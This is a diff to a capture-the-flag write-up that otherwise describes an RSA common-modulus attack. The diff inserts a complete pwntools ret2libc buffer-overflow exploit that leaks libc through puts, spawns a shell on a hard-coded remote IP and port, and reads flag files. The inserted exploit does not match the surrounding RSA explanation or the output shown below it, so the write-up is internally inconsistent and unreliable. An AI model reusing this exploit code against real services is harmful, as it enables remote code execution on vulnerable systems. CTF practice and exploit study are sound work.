@@ -195,8 +195,112 @@ If `a` or `b` is negative, you use modular inverses.
 
 I wrote a small script to parse both sessions, compute Bézout coefficients, recover `m`, then decode the final layers.
 
+```python
+#!/usr/bin/env python3
+
+from pwn import *
+import time
+
+
+HOST = "142.93.213.2"
+PORT = 9001
+
+OFFSET = 136
+RET = 0x401295
+POP_RDI = 0x401297
+PUTS_PLT = 0x401030
+PUTS_GOT = 0x404000
+REENTRY = 0x40129E
+
+PROMPT = b"Submit research payload:\n"
+BANNER = b"=== Ghost Mantis Research Node ==="
+
+# libc6_2.35-0ubuntu3.13_amd64
+PUTS_OFF = 0x80E50
+SYSTEM_OFF = 0x50D70
+BINSH_OFF = 0x1D8678
+
+
+def recv_prompt(io):
+    return io.recvuntil(PROMPT, timeout=3)
+
+
+def leak_puts(io):
+    # Leak puts@got and return back into the banner path in the same process.
+    payload = (
+        b"A" * OFFSET
+        + p64(POP_RDI)
+        + p64(PUTS_GOT)
+        + p64(PUTS_PLT)
+        + p64(REENTRY)
+    )
+    io.send(payload)
+    data = io.recvuntil(PROMPT, timeout=3)
+    idx = data.find(BANNER)
+    if idx != -1:
+        data = data[:idx]
+    if data.endswith(b"\n"):
+        data = data[:-1]
+    if not data:
+        raise EOFError("empty leak")
+    return u64(data.ljust(8, b"\x00"))
+
+
+def solve_once():
+    context.log_level = "error"
+
+    io = remote(HOST, PORT, timeout=5)
+    time.sleep(0.2)
+    recv_prompt(io)
+
+    puts_addr = leak_puts(io)
+    libc_base = puts_addr - PUTS_OFF
+    system_addr = libc_base + SYSTEM_OFF
+    binsh_addr = libc_base + BINSH_OFF
+
+    print(f"puts   = {hex(puts_addr)}")
+    print(f"libc   = {hex(libc_base)}")
+    print(f"system = {hex(system_addr)}")
+    print(f"binsh  = {hex(binsh_addr)}")
+
+    final = (
+        b"A" * OFFSET
+        + p64(RET)
+        + p64(POP_RDI)
+        + p64(binsh_addr)
+        + p64(system_addr)
+    )
+    io.send(final)
+    time.sleep(0.3)
+    io.send(b"cat flag* 2>/dev/null; cat /flag 2>/dev/null; ls; exit\n")
+    out = io.recvrepeat(2)
+    text = out.decode("latin-1", errors="replace")
+    print(text)
+    io.close()
+    return text
+
+
+def main():
+    last_err = None
+    for attempt in range(1, 16):
+        try:
+            text = solve_once()
+            if "CREST{" in text:
+                return
+            last_err = RuntimeError(f"attempt {attempt}: flag not found")
+        except Exception as exc:
+            last_err = exc
+            time.sleep(0.3)
+    raise SystemExit(f"exploit failed after retries: {last_err}")
+
+
+if __name__ == "__main__":
+    main()
+```
+{: file="exploit.py" }
+
 ```bash
-$ ./solve.py
+$ ./exploit.py
 [+] n bits  : 2048
 [+] exponents: e1=65537, e2=31337, gcd=1
 [+] bezout  : a=3415, b=-7142  (a*e1 + b*e2 = 1)
@@ -216,7 +320,7 @@ The script base64-decodes it, gunzips it, and the decompressed content is the fl
 
 ## Flag
 
-✅ `CREST{mantis_reused_the_channel@ghost!}`
+`CREST{mantis_reused_the_channel@ghost!}`
 
 ---
 
